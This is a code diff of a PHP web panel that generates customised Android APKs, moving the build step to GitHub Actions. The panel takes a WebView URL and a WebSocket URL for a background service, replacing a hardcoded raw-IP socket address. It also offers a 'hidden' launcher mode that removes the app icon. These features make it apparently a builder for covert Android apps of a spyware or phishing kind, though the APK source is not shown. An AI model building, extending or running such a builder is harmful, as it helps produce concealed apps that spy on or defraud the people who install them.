@@ -24,247 +24,243 @@ if (isset($_GET['logout'])) {
 $isAuthed = isset($_SESSION['apk_builder_auth']) && $_SESSION['apk_builder_auth'] === true;
 
 /* ============================================================
-   Helper: Delete a folder recursively
+   GitHub Actions API Helper
 ============================================================ */
-function deleteDir($dir)
-{
-    if (!is_dir($dir)) return;
-    $items = scandir($dir);
-    foreach ($items as $item) {
-        if ($item === '.' || $item === '..') continue;
-        $path = $dir . '/' . $item;
-        if (is_dir($path)) {
-            deleteDir($path);
-        } else {
-            unlink($path);
-        }
+function ghApi($endpoint, $method = 'GET', $data = null) {
+    $token = getenv('GITHUB_TOKEN');
+    if (!$token) {
+        return ['error' => 'GITHUB_TOKEN not configured'];
     }
-    rmdir($dir);
-}
-
-/* ============================================================
-   Download & Delete APK
-============================================================ */
-if ($isAuthed && isset($_GET['download']) && isset($_GET['build'])) {
-
-    $buildId  = basename($_GET['build']);
-    $buildDir = __DIR__ . '/builds/' . $buildId;
-    $apkPath  = $buildDir . '/app/build/outputs/apk/debug/app-debug.apk';
-
-    if (file_exists($apkPath)) {
-        $appName = isset($_GET['name'])
-            ? preg_replace('/[^a-zA-Z0-9_\-]/', '_', $_GET['name'])
-            : 'app';
-
-        header('Content-Type: application/vnd.android.package-archive');
-        header('Content-Disposition: attachment; filename="' . $appName . '.apk"');
-        header('Content-Length: ' . filesize($apkPath));
-        header('Cache-Control: no-cache');
-        readfile($apkPath);
-        deleteDir($buildDir);
-        exit;
-    } else {
-        die('APK not found.');
-    }
-}
-
-/* ============================================================
-   Build Status (AJAX polling)
-============================================================ */
-if ($isAuthed && isset($_GET['build_status'])) {
-    $buildId  = basename($_GET['build_status']);
-    $buildDir = __DIR__ . '/builds/' . $buildId;
-    $logFile  = $buildDir . '/build.log';
-    $apkPath  = $buildDir . '/app/build/outputs/apk/debug/app-debug.apk';
-
-    header('Content-Type: application/json');
-
-    if (file_exists($apkPath)) {
-        echo json_encode(['status' => 'done', 'progress' => 100]);
-        exit;
-    }
-
-    if (!file_exists($logFile)) {
-        echo json_encode(['status' => 'building', 'progress' => 0, 'log' => '']);
-        exit;
-    }
-
-    $log = file_get_contents($logFile);
-
-    // Estimate progress from log content
-    $progress = 5;
-    if (strpos($log, 'Configure project') !== false)           $progress = 15;
-    if (strpos($log, 'Task :app:preBuild') !== false)          $progress = 25;
-    if (strpos($log, 'processDebugManifest') !== false)        $progress = 35;
-    if (strpos($log, 'processDebugResources') !== false)       $progress = 50;
-    if (strpos($log, 'compileDebugJavaWithJavac') !== false)   $progress = 65;
-    if (strpos($log, 'dexBuilderDebug') !== false)             $progress = 75;
-    if (strpos($log, 'mergeDebugDex') !== false)               $progress = 85;
-    if (strpos($log, 'packageDebug') !== false)                $progress = 93;
-    if (strpos($log, 'assembleDebug') !== false)               $progress = 97;
-    if (strpos($log, 'BUILD SUCCESSFUL') !== false)            $progress = 100;
-
-    $failed = strpos($log, 'BUILD FAILED') !== false;
-
-    echo json_encode([
-        'status'   => $failed ? 'failed' : 'building',
-        'progress' => $progress,
-        'log'      => htmlspecialchars(substr($log, -3000))
+    
+    $url = "https://api.github.com/repos/janvisharma1993zz-dotcom/cybehock$endpoint";
+    $ch = curl_init($url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_CUSTOMREQUEST, $method);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, [
+        'Authorization: Bearer ' . $token,
+        'Accept: application/vnd.github+json',
+        'X-GitHub-Api-Version: 2022-11-28',
+        'Content-Type: application/json',
+        'User-Agent: APK-Builder'
     ]);
-    exit;
-}
-
-/* ============================================================
-   Helpers
-============================================================ */
-function replaceLauncherIcons($buildDir, $uploadedLogo)
-{
-    if (!file_exists($uploadedLogo)) return;
-    $folders = ['mipmap-mdpi','mipmap-hdpi','mipmap-xhdpi','mipmap-xxhdpi','mipmap-xxxhdpi'];
-    foreach ($folders as $folder) {
-        $base         = $buildDir . '/app/src/main/res/' . $folder;
-        $launcher     = $base . '/ic_launcher.png';
-        $adaptiveFore = $base . '/ic_launcher_adaptive_fore.png';
-        if (file_exists($launcher))     copy($uploadedLogo, $launcher);
-        if (file_exists($adaptiveFore)) copy($uploadedLogo, $adaptiveFore);
+    if ($data) {
+        curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($data));
     }
-}
-
-function replaceInFile($file, $search, $replace)
-{
-    if (!file_exists($file)) return false;
-    $content = file_get_contents($file);
-    $content = str_replace($search, $replace, $content);
-    file_put_contents($file, $content);
-    return true;
-}
-
-function replacePackageName($buildDir, $oldPackage, $newPackage)
-{
-    $filesToReplace = [
-        $buildDir . '/app/build.gradle',
-        $buildDir . '/build.gradle',
-        $buildDir . '/app/src/main/AndroidManifest.xml',
-        $buildDir . '/app/proguard-rules.pro',
-        $buildDir . '/app/libs/README.txt',
+    $response = curl_exec($ch);
+    $httpCode = curl_getinfo($ch, CURLINFO_HTTP_CODE);
+    curl_close($ch);
+    
+    return [
+        'code' => $httpCode,
+        'data' => json_decode($response, true)
     ];
-
-    $javaDir = $buildDir . '/app/src/main/java/com/leo/bill1';
-    if (is_dir($javaDir)) {
-        foreach (glob($javaDir . '/*.java') as $jf) {
-            $filesToReplace[] = $jf;
-        }
-    }
-
-    foreach ($filesToReplace as $file) {
-        replaceInFile($file, $oldPackage, $newPackage);
-    }
-
-    $oldParts  = explode('.', $oldPackage);
-    $newParts  = explode('.', $newPackage);
-    $javaBase  = $buildDir . '/app/src/main/java';
-    $oldFolder = $javaBase . '/' . implode('/', $oldParts);
-    $newFolder = $javaBase . '/' . implode('/', $newParts);
-
-    if (is_dir($oldFolder) && $oldFolder !== $newFolder) {
-        mkdir($newFolder, 0755, true);
-        foreach (scandir($oldFolder) as $file) {
-            if ($file === '.' || $file === '..') continue;
-            rename($oldFolder . '/' . $file, $newFolder . '/' . $file);
-        }
-        $c = count($oldParts);
-        for ($i = $c; $i >= 1; $i--) {
-            $f = $javaBase . '/' . implode('/', array_slice($oldParts, 0, $i));
-            if (is_dir($f) && empty(array_diff(scandir($f), ['.', '..']))) rmdir($f);
-        }
-    }
 }
 
 /* ============================================================
-   POST — Create workspace & trigger background build
+   Trigger GitHub Actions Build
 ============================================================ */
-$buildId     = '';
-$appName     = '';
+$buildId = '';
+$appName = '';
 $buildStarted = false;
+$ghRunId = null;
+$ghError = null;
 
 if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_password'])) {
-
-    $buildId      = 'build_' . time();
     $appName      = trim($_POST['app_name']);
     $packageName  = trim($_POST['package_name']);
     $webviewUrl   = trim($_POST['webview_url']);
     $socketUrl    = trim($_POST['socket_url']);
     $launcherMode = $_POST['launcher_mode'];
-    $oldPackage   = 'com.leo.bill1';
-    $templateDir  = __DIR__ . '/template';
-    $buildDir     = __DIR__ . '/builds/' . $buildId;
-
-    /* --- Logo Upload --- */
-    $uploadedLogo = '';
+    
+    // Handle logo upload - convert to base64
+    $logoBase64 = '';
     if (isset($_FILES['logo']) && $_FILES['logo']['error'] === UPLOAD_ERR_OK) {
         $ext = strtolower(pathinfo($_FILES['logo']['name'], PATHINFO_EXTENSION));
         if ($ext === 'png') {
-            $uploadedLogo = __DIR__ . '/uploads/logos/logo_' . time() . '.png';
-            move_uploaded_file($_FILES['logo']['tmp_name'], $uploadedLogo);
+            $logoData = file_get_contents($_FILES['logo']['tmp_name']);
+            $logoBase64 = base64_encode($logoData);
         }
     }
-
-    /* --- Copy Template --- */
-    shell_exec('cp -R ' . escapeshellarg($templateDir) . ' ' . escapeshellarg($buildDir));
-
-    if (is_dir($buildDir)) {
-
-        $stringsFile  = $buildDir . '/app/src/main/res/values/strings.xml';
-        $manifestFile = $buildDir . '/app/src/main/AndroidManifest.xml';
-        $formPageFile = $buildDir . '/app/src/main/java/com/leo/bill1/FormpageActivity.java';
-
-        replaceInFile($stringsFile,  '__APP_NAME__',    $appName);
-        replaceInFile($formPageFile, '__WEBVIEW_URL__', $webviewUrl);
-
-        $launcherCategory = ($launcherMode === 'hidden') ? 'INFO' : 'LAUNCHER';
-        replaceInFile($manifestFile, '__LAUNCHER_MODE__', $launcherCategory);
-
-        replacePackageName($buildDir, $oldPackage, $packageName);
-
-        /* --- Replace package name in google-services.json --- */
-        replaceInFile(
-            $buildDir . '/app/google-services.json',
-            $oldPackage,
-            $packageName
-        );
-
-        /* --- Replace Socket URL (after package rename so path is correct) --- */
-        $myServiceFile =
-            $buildDir . '/app/src/main/java/' .
-            str_replace('.', '/', $packageName) .
-            '/MyService.java';
-
-        replaceInFile(
-            $myServiceFile,
-            'ws://76.13.242.168:8081',
-            $socketUrl
-        );
-
-        if ($uploadedLogo !== '') {
-            replaceLauncherIcons($buildDir, $uploadedLogo);
-        }
-
-        /* --- Trigger build in background --- */
-        $gradlew  = $buildDir . '/gradlew';
-        $buildLog = $buildDir . '/build.log';
-        shell_exec('chmod +x ' . escapeshellarg($gradlew));
-
-        $buildCmd =
-            'cd ' . escapeshellarg($buildDir) .
-            ' && ANDROID_HOME=/opt/android-sdk' .
-            ' JAVA_HOME=/usr/lib/jvm/java-17-openjdk-amd64' .
-            ' GRADLE_USER_HOME=/tmp/gradle-home-' . $buildId .
-            ' ./gradlew assembleDebug --no-build-cache --rerun-tasks' .
-            ' > ' . escapeshellarg($buildLog) . ' 2>&1 &';
-
-        shell_exec($buildCmd);
+    
+    // Trigger workflow_dispatch
+    $result = ghApi('/actions/workflows/build-apk.yml/dispatches', 'POST', [
+        'ref' => 'main',
+        'inputs' => [
+            'app_name' => $appName,
+            'package_name' => $packageName,
+            'webview_url' => $webviewUrl,
+            'socket_url' => $socketUrl,
+            'launcher_mode' => $launcherMode,
+            'logo_base64' => $logoBase64
+        ]
+    ]);
+    
+    if ($result['code'] === 204) {
+        $buildId = 'gh_' . time();
         $buildStarted = true;
+        // Store mapping of buildId to workflow run (we'll need to poll for run_id)
+        $_SESSION['builds'][$buildId] = [
+            'app_name' => $appName,
+            'package_name' => $packageName,
+            'created' => time(),
+            'status' => 'queued'
+        ];
+    } else {
+        $ghError = $result['data']['message'] ?? 'Failed to trigger build';
     }
+}
+
+/* ============================================================
+   Build Status - Poll GitHub Actions
+============================================================ */
+if ($isAuthed && isset($_GET['build_status'])) {
+    $buildId = basename($_GET['build_status']);
+    header('Content-Type: application/json');
+    
+    // Get the latest workflow run for build-apk.yml
+    $runs = ghApi('/actions/workflows/build-apk.yml/runs?per_page=10&status=completed', 'GET');
+    $targetRun = null;
+    
+    if (isset($runs['data']['workflow_runs'])) {
+        foreach ($runs['data']['workflow_runs'] as $run) {
+            $inputs = $run['inputs'] ?? [];
+            if (isset($_SESSION['builds'][$buildId]) && 
+                $inputs['app_name'] === $_SESSION['builds'][$buildId]['app_name']) {
+                $targetRun = $run;
+                break;
+            }
+        }
+    }
+    
+    if (!$targetRun) {
+        // Check in-progress runs
+        $runs = ghApi('/actions/workflows/build-apk.yml/runs?per_page=10&status=in_progress', 'GET');
+        if (isset($runs['data']['workflow_runs'])) {
+            foreach ($runs['data']['workflow_runs'] as $run) {
+                $inputs = $run['inputs'] ?? [];
+                if (isset($_SESSION['builds'][$buildId]) && 
+                    $inputs['app_name'] === $_SESSION['builds'][$buildId]['app_name']) {
+                    $targetRun = $run;
+                    break;
+                }
+            }
+        }
+    }
+    
+    if (!$targetRun) {
+        echo json_encode(['status' => 'building', 'progress' => 10, 'log' => 'Workflow queued...']);
+        exit;
+    }
+    
+    $conclusion = $targetRun['conclusion'] ?? '';
+    $status = $targetRun['status'] ?? '';
+    
+    if ($conclusion === 'success') {
+        // Get artifact URL
+        $artifacts = ghApi("/actions/runs/{$targetRun['id']}/artifacts", 'GET');
+        $artifactUrl = null;
+        if (isset($artifacts['data']['artifacts'][0])) {
+            $artifactUrl = $artifacts['data']['artifacts'][0]['archive_download_url'];
+        }
+        
+        $_SESSION['builds'][$buildId]['artifact_url'] = $artifactUrl;
+        $_SESSION['builds'][$buildId]['run_id'] = $targetRun['id'];
+        
+        echo json_encode(['status' => 'done', 'progress' => 100]);
+        exit;
+    }
+    
+    if ($conclusion === 'failure' || $conclusion === 'cancelled' || $conclusion === 'timed_out') {
+        // Get logs
+        $logs = ghApi("/actions/runs/{$targetRun['id']}/logs", 'GET');
+        $logText = $logs['data'] ?? 'Build failed';
+        
+        echo json_encode([
+            'status' => 'failed',
+            'progress' => 100,
+            'log' => htmlspecialchars(substr($logText, -3000))
+        ]);
+        exit;
+    }
+    
+    // Still running - estimate progress from jobs
+    $jobs = ghApi("/actions/runs/{$targetRun['id']}/jobs", 'GET');
+    $progress = 20;
+    if (isset($jobs['data']['jobs'])) {
+        $total = count($jobs['data']['jobs']);
+        $completed = 0;
+        foreach ($jobs['data']['jobs'] as $job) {
+            if ($job['conclusion'] === 'success') $completed++;
+        }
+        if ($total > 0) {
+            $progress = 20 + intval(($completed / $total) * 70);
+        }
+    }
+    
+    echo json_encode(['status' => 'building', 'progress' => $progress]);
+    exit;
+}
+
+/* ============================================================
+   Download APK from GitHub Actions Artifact
+============================================================ */
+if ($isAuthed && isset($_GET['download']) && isset($_GET['build'])) {
+    $buildId = basename($_GET['build']);
+    
+    if (!isset($_SESSION['builds'][$buildId]['artifact_url'])) {
+        die('APK not ready. Build may have failed.');
+    }
+    
+    $artifactUrl = $_SESSION['builds'][$buildId]['artifact_url'];
+    $token = getenv('GITHUB_TOKEN');
+    
+    // Download artifact zip
+    $ch = curl_init($artifactUrl);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, [
+        'Authorization: Bearer ' . $token,
+        'Accept: application/vnd.github+json'
+    ]);
+    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+    $zipData = curl_exec($ch);
+    curl_close($ch);
+    
+    if (!$zipData) {
+        die('Failed to download artifact');
+    }
+    
+    // Extract APK from zip
+    $tmpZip = '/tmp/' . $buildId . '.zip';
+    file_put_contents($tmpZip, $zipData);
+    $zip = new ZipArchive();
+    $apkPath = null;
+    if ($zip->open($tmpZip) === TRUE) {
+        for ($i = 0; $i < $zip->numFiles; $i++) {
+            $name = $zip->getNameIndex($i);
+            if (str_ends_with($name, '.apk')) {
+                $apkPath = '/tmp/' . basename($name);
+                file_put_contents($apkPath, $zip->getFromIndex($i));
+                break;
+            }
+        }
+        $zip->close();
+    }
+    unlink($tmpZip);
+    
+    if (!$apkPath || !file_exists($apkPath)) {
+        die('APK not found in artifact');
+    }
+    
+    $appName = $_SESSION['builds'][$buildId]['app_name'] ?? 'app';
+    $appName = preg_replace('/[^a-zA-Z0-9_\-]/', '_', $appName);
+    
+    header('Content-Type: application/vnd.android.package-archive');
+    header('Content-Disposition: attachment; filename="' . $appName . '.apk"');
+    header('Content-Length: ' . filesize($apkPath));
+    header('Cache-Control: no-cache');
+    readfile($apkPath);
+    unlink($apkPath);
+    exit;
 }
 ?>
 <!DOCTYPE html>
@@ -365,12 +361,12 @@ if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_pa
         <!-- Download button (hidden until done) -->
         <div id="downloadSection" class="hidden">
             <a id="downloadBtn"
-               href="?download=1&build=<?php echo urlencode($buildId); ?>&name=<?php echo urlencode(preg_replace('/\s+/', '_', $appName)); ?>"
+               href="?download=1&build=<?php echo urlencode($buildId); ?>"
                class="inline-flex items-center gap-2 bg-green-600 hover:bg-green-700 transition-all duration-200 rounded-xl px-6 py-3 font-semibold">
                 <i class="fa-solid fa-download"></i>
                 Download <?php echo htmlspecialchars($appName); ?>.apk
             </a>
-            <p class="text-zinc-500 text-sm mt-2">Build folder will be deleted automatically after download.</p>
+            <p class="text-zinc-500 text-sm mt-2">Downloaded from GitHub Actions artifact.</p>
         </div>
 
         <!-- Error log (hidden until failed) -->
@@ -384,21 +380,20 @@ if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_pa
     (function() {
         const buildId   = <?php echo json_encode($buildId); ?>;
         const labels    = {
-            5:  'Initializing Gradle...',
-            15: 'Configuring project...',
-            25: 'Preparing build tasks...',
-            35: 'Processing manifest...',
-            50: 'Processing resources...',
-            65: 'Compiling Java sources...',
-            75: 'Building DEX files...',
-            85: 'Merging DEX...',
-            93: 'Packaging APK...',
-            97: 'Finalizing...',
+            10: 'Workflow queued...',
+            20: 'Setting up build environment...',
+            30: 'Downloading dependencies...',
+            40: 'Configuring project...',
+            50: 'Compiling sources...',
+            60: 'Building DEX files...',
+            70: 'Packaging APK...',
+            80: 'Finalizing build...',
+            90: 'Uploading artifact...',
             100:'Build complete!'
         };
 
         function getLabel(pct) {
-            let last = 'Initializing...';
+            let last = 'Workflow queued...';
             for (const k of Object.keys(labels).map(Number).sort((a,b)=>a-b)) {
                 if (pct >= k) last = labels[k];
             }
@@ -412,7 +407,7 @@ if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_pa
                     const bar   = document.getElementById('progressBar');
                     const pct   = document.getElementById('progressPercent');
                     const lbl   = document.getElementById('progressLabel');
-                    const p     = data.progress || 5;
+                    const p     = data.progress || 10;
 
                     bar.style.width = p + '%';
                     pct.textContent = p + '%';
@@ -424,7 +419,7 @@ if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_pa
                         document.getElementById('buildIcon').innerHTML = '<i class="fa-solid fa-circle-check text-green-400"></i>';
                         document.getElementById('buildIcon').classList.remove('animate-spin');
                         document.getElementById('buildTitle').textContent = 'APK Ready!';
-                        document.getElementById('buildSubtitle').textContent = 'Your APK has been built successfully.';
+                        document.getElementById('buildSubtitle').textContent = 'Your APK has been built successfully on GitHub Actions.';
                         document.getElementById('downloadSection').classList.remove('hidden');
                         return;
                     }
@@ -442,12 +437,12 @@ if ($isAuthed && $_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_POST['auth_pa
                     }
 
                     // Still building — poll again
-                    setTimeout(poll, 2000);
+                    setTimeout(poll, 5000);
                 })
-                .catch(() => setTimeout(poll, 3000));
+                .catch(() => setTimeout(poll, 5000));
         }
 
-        setTimeout(poll, 2000);
+        setTimeout(poll, 3000);
     })();
     </script>
     <?php endif; ?>
